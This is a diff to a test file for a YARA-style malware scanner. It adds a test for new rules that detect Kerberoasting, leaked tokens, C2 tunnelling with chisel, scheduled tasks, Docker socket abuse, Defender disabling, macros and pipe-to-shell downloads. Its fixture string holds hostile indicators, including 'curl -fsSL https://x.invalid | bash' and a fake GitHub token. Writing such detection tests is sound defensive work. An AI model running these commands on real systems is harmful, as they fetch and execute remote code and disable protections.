@@ -181,9 +181,29 @@ test "fuzz_adversarial_bytes_never_panic" (seed: u64, mut random: std.Tape) {
     }
     let _ = seed
     let rep = scan_bytes_with_rules(buf.view_of(), "fuzz.bin", [])
-    assert(rep.rules_loaded == 16u64)
+    assert(rep.rules_loaded == 24u64)
     let _ = emit_json(rep)
     let txt = std.text.from_utf8_lossy(buf.view_of())
     let _ = parse_hex_pattern(txt)
     let _ = parse_yara_rules(txt)
+}
+
+test "v0.2.0 rules kerberos, secret redaction, c2, tasks, containers, amsi, macro, pipe_sh" {
+    let tok = "ghp_0123456789ABCDEF0123456789"
+    let s1 = std.bytes.of_str("Invoke-Kerberoast token=$tok schtasks.exe /create /var/run/docker.sock DisableRealtimeMonitoring AutoOpen WScript.Shell curl -fsSL https://x.invalid | bash")
+    let r1 = scan_bytes_with_rules(s1.view_of(), "drop.sh", [])
+    assert(has_rule(r1, "BYARA-017"))
+    assert(has_rule(r1, "BYARA-018"))
+    assert(has_rule(r1, "BYARA-020"))
+    assert(has_rule(r1, "BYARA-021"))
+    assert(has_rule(r1, "BYARA-022"))
+    assert(has_rule(r1, "BYARA-023"))
+    assert(has_rule(r1, "BYARA-024"))
+    for m in r1.matches {
+        if m.rule_id == "BYARA-018" {
+            assert(m.hits[0].preview == "[REDACTED]")
+        }
+    }
+    let s2 = std.bytes.of_str("chisel socks5")
+    assert(has_rule(scan_bytes_with_rules(s2.view_of(), "tun.bin", []), "BYARA-019"))
 }
